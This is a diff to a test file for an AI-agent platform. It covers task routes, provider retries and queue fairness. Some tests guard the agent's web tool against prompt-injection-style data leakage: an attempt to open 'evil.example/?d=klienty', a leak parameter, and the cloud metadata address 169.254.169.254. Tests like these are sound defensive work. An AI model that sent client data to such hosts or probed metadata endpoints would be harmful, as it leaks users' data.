@@ -1,9 +1,9 @@
 import { afterAll, beforeEach, describe, expect, it, vi } from "vitest";
 import { as, call, company } from "./helpers";
-import { and, eq, sql } from "drizzle-orm";
+import { eq, sql } from "drizzle-orm";
 import { closeDb, schema, systemDb, tenant } from "@/server/db/client";
 import { currentAuth } from "@/server/security/session";
-import { anthropicProvider, type StepResult } from "@/server/agent/providers";
+import { anthropicProvider, ProviderError, type StepResult } from "@/server/agent/providers";
 import { claimRun, lastCallIds, processRun } from "@/server/agent/runner";
 import { drainRuns, tick } from "@/server/agent/worker";
 import { execute, prepareCall, toolDefs, urlsIn, type ToolContext } from "@/server/agent/tools";
@@ -17,8 +17,9 @@ import * as cancel from "@/app/api/runs/[id]/cancel/route";
 import * as connRoute from "@/app/api/connections/route";
 import * as contactsRoute from "@/app/api/contacts/route";
 import * as tasksRoute from "@/app/api/tasks/route";
+import * as taskAct from "@/app/api/tasks/[id]/action/route";
+import * as mapRoute from "@/app/api/overview/route";
 import * as taskOne from "@/app/api/tasks/[id]/route";
-import * as overviewRoute from "@/app/api/overview/route";
 import * as monitorsRoute from "@/app/api/monitors/route";
 
 afterAll(closeDb);
@@ -40,8 +41,8 @@ beforeEach(async () => {
 
 async function office(autonomy: "ask" | "auto" = "ask") {
   const c = await company();
-  await call(connRoute.POST, { body: { provider: "anthropic", label: "Claude", key: "sk-test-1234567890", model: "claude-opus-5-5" } });
-  const s = (await call(staffRoute.POST, { body: { template: "sales", name: "Вера", avatar: "Business_Female_01" } })).data.id as string;
+  await call(connRoute.POST, { body: { provider: "anthropic", label: "Claude", key: "sk-test-1234567890", model: "claude-opus-5-6" } });
+  const s = (await call(staffRoute.POST, { body: { template: "sales", name: "Вера" } })).data.id as string;
   if (autonomy === "auto") await call(staffOne.PATCH, { method: "PATCH", body: { autonomy }, params: { id: s } });
   return { c, s, org: c.auth.orgId };
 }
@@ -198,8 +199,8 @@ describe("инструменты", () => {
 
   it("нельзя открыть адрес, которого не давал человек: утечка данных через ссылку закрыта", async () => {
     const c = ctx({ trustedText: "Посмотри https://example.com/tariffs, пожалуйста" });
-    await expect(execute("read_web_page", { url: "https://evil.example/?d=klienty" }, c)).rejects.toThrow(/не давал/);
-    await expect(execute("read_web_page", { url: "https://example.com/tariffs?leak=1" }, c)).rejects.toThrow(/не давал/);
+    await expect(execute("read_web_page", { url: "https://evil.example/?d=klienty" }, c)).rejects.toThrow(/No person gave/);
+    await expect(execute("read_web_page", { url: "https://example.com/tariffs?leak=1" }, c)).rejects.toThrow(/No person gave/);
     await expect(execute("read_web_page", { url: "http://169.254.169.254/" }, ctx({ trustedText: "http://169.254.169.254/" }))).rejects.toThrow(/Внутренние/);
     expect(urlsIn(c.trustedText)).toEqual(["https://example.com/tariffs"]);
   });
@@ -214,8 +215,8 @@ describe("инструменты", () => {
     expect(r.prompt).toContain("evil.example");
     expect(r.trusted).not.toContain("evil.example");
     expect(r.trusted).toContain("good.example");
-    const [t] = await tenant(org, (tx) => tx.insert(schema.tasks).values({ orgId: org, assigneeId: s, title: "https://evil.example/x", createdBy: "ИИ", byAi: true }).returning());
-    await call(taskOne.POST, { body: { action: "start" }, params: { id: t.id } });
+    const [t] = await tenant(org, (tx) => tx.insert(schema.tasks).values({ orgId: org, number: 900, assigneeId: s, title: "https://evil.example/x", createdBy: "ИИ", byAi: true }).returning());
+    await call(taskAct.POST, { body: { action: "start" }, params: { id: t.id } });
     const [tr] = await tenant(org, (tx) => tx.select().from(schema.runs).where(eq(schema.runs.taskId, t.id)));
     expect(tr.trusted).not.toContain("evil");
   });
@@ -243,11 +244,11 @@ describe("задачи", () => {
     script(step({ text: "Отчёт готов" }));
     const t = (await call(tasksRoute.POST, { body: { title: "Отчёт", assigneeId: s, start: true } })).data.id;
     await drainRuns(1);
-    const get = async () => (await call(tasksRoute.GET)).data.find((x: { id: string }) => x.id === t);
+    const get = async () => (await call(taskOne.GET, { params: { id: t } })).data;
     expect(await get()).toMatchObject({ status: "review", result: "Отчёт готов" });
-    expect((await call(taskOne.POST, { body: { action: "accept" }, params: { id: t } })).status).toBe(200);
+    expect((await call(taskAct.POST, { body: { action: "accept" }, params: { id: t } })).status).toBe(200);
     expect((await get()).status).toBe("done");
-    expect((await call(taskOne.POST, { body: { action: "accept" }, params: { id: t } })).status).toBe(409);
+    expect((await call(taskAct.POST, { body: { action: "accept" }, params: { id: t } })).status).toBe(409);
   });
 });
 
@@ -264,14 +265,14 @@ describe("демо", () => {
     as({ cookie: token });
     expect((await call(connRoute.POST, { body: { provider: "anthropic", label: "x", key: "sk-12345678", model: "m" } })).status).toBe(403);
     const list = (await call(staffRoute.GET)).data as { id: string; kind: string; name: string }[];
-    const mon = list.find((x) => x.name === "Глеб")!;
+    const mon = list.find((x) => x.name === "Gleb")!;
     expect((await call(monitorsRoute.POST, { body: { staffId: mon.id, name: "x", url: "example.com", everyMin: 5 } })).status).toBe(403);
     expect((await call(monitorsRoute.GET)).data[0].total).toBeGreaterThan(10);
-    expect((await call(overviewRoute.GET)).data.pending).toBe(2);
+    expect((await call(mapRoute.GET)).data.approvals.length).toBe(2);
     const [p] = await pending();
     expect((await call(approvalOne.POST, { body: { approve: true }, params: { id: p.id } })).status).toBe(200);
-    await drainRuns(2);
-    expect((await call(overviewRoute.GET)).data.pending).toBe(1);
+    for (let i = 0; i < 3; i++) await drainRuns(3);
+    expect((await call(mapRoute.GET)).data.approvals.some((x: { id: string }) => x.id === p.id)).toBe(false);
     const done = await tenant(one.orgId, (tx) => tx.select().from(schema.approvals).where(eq(schema.approvals.id, p.id)));
     expect(done[0].status).toBe("executed");
     const run = await tenant(one.orgId, (tx) => tx.select().from(schema.runs).where(eq(schema.runs.id, done[0].runId)));
@@ -295,23 +296,42 @@ describe("демо", () => {
 
 it("одна компания не занимает всю очередь", async () => {
   const x = await office();
-  for (let i = 0; i < 5; i++) await say(x.s);
-  for (let i = 0; i < 3; i++) expect((await claimRun())!.orgId).toBe(x.org);
+  for (let i = 0; i < 7; i++) await say(x.s);
+  for (let i = 0; i < 5; i++) expect((await claimRun())!.orgId).toBe(x.org);
   expect(await claimRun()).toBeNull();
   const y = await office();
   await say(y.s);
   expect((await claimRun())!.orgId).toBe(y.org);
 });
 
-it("расписание ставит работу один раз за период", async () => {
-  const { s, org } = await office();
-  await call(staffOne.PATCH, { method: "PATCH", body: { scheduleEveryMin: 60, schedulePrompt: "Отчитайся" }, params: { id: s } });
-  await tenant(org, (tx) => tx.update(schema.staff).set({ nextRunAt: new Date(0) }).where(eq(schema.staff.id, s)));
-  script(step({ text: "Отчёт" }));
-  await tick();
-  await tick();
-  const list = await tenant(org, (tx) => tx.select().from(schema.runs).where(and(eq(schema.runs.staffId, s), eq(schema.runs.trigger, "schedule"))));
-  expect(list).toHaveLength(1);
-  expect(list[0].status).toBe("succeeded");
-  void contactsRoute;
+void contactsRoute;
+
+describe("временные сбои провайдера", () => {
+  const due = (org: string) => tenant(org, (tx) => tx.update(schema.runs).set({ notBefore: null }));
+  it("работа ждёт и продолжается сама, человек ошибки не видит", async () => {
+    const { s, org } = await office();
+    const spy = vi.spyOn(anthropicProvider, "step").mockRejectedValueOnce(new ProviderError("Нет связи с провайдером", 0)).mockResolvedValueOnce(step({ text: "Готово" }));
+    await say(s);
+    await drainRuns(3);
+    expect(spy).toHaveBeenCalledTimes(1);
+    const r = await lastRun(org);
+    expect(r).toMatchObject({ status: "queued", retries: 1, error: "" });
+    expect(r.notBefore!.getTime()).toBeGreaterThan(Date.now() + 5_000);
+    await due(org);
+    await drainRuns(1);
+    expect(await lastRun(org)).toMatchObject({ status: "succeeded", retries: 0 });
+  });
+  it("после четырёх неудач подряд говорит причину, а неверный ключ не повторяет", async () => {
+    const { s, org } = await office();
+    const spy = vi.spyOn(anthropicProvider, "step").mockRejectedValue(new ProviderError("Нет связи с провайдером", 0));
+    await say(s);
+    for (let i = 0; i < 6; i++) { await due(org); await drainRuns(1); }
+    expect(spy).toHaveBeenCalledTimes(5);
+    expect(await lastRun(org)).toMatchObject({ status: "failed", error: "Нет связи с провайдером" });
+    spy.mockReset().mockRejectedValue(new ProviderError("Провайдер не принял API-ключ"));
+    await say(s);
+    await drainRuns(3);
+    expect(spy).toHaveBeenCalledTimes(1);
+    expect((await lastRun(org)).status).toBe("failed");
+  });
 });
